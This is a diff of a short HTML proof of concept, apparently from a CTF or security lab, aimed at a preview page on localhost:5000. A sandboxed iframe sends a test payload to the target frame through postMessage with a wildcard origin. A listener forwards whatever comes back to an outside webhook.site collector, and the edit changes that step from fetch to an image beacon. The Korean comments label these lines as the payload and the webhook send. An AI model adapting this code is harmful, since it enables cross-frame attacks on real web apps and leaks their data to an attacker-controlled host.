@@ -1,13 +1,25 @@
 <!DOCTYPE html>
 <html>
 <body>
-<iframe name="target" src="http://localhost:5000/preview"></iframe>
-<iframe sandbox="allow-scripts" srcdoc="<script>
-parent.frames['target'].postMessage('1+1', '*');
-</script>"></iframe>
+<h1>Simple Test</h1>
+
+<iframe name="preview" src="http://localhost:5000/preview"></iframe>
+
+<iframe sandbox="allow-scripts" srcdoc="
+<script>
+// 가장 단순한 payload: 그냥 숫자
+setTimeout(() => {
+  window.parent.frames.preview.postMessage('2+2', '*');
+}, 500);
+</script>
+"></iframe>
+
 <script>
 window.addEventListener('message', (e) => {
-  fetch('https://webhook.site/06d38d63-1ece-4170-9ba4-0a4e53b9fda1?test=' + e.data);
+  console.log('Got:', e.data);
+  // 웹훅으로 보내기
+  const img = new Image();
+  img.src = 'https://webhook.site/06d38d63-1ece-4170-9ba4-0a4e53b9fda1?got=' + encodeURIComponent(e.data);
 });
 </script>
 </body>
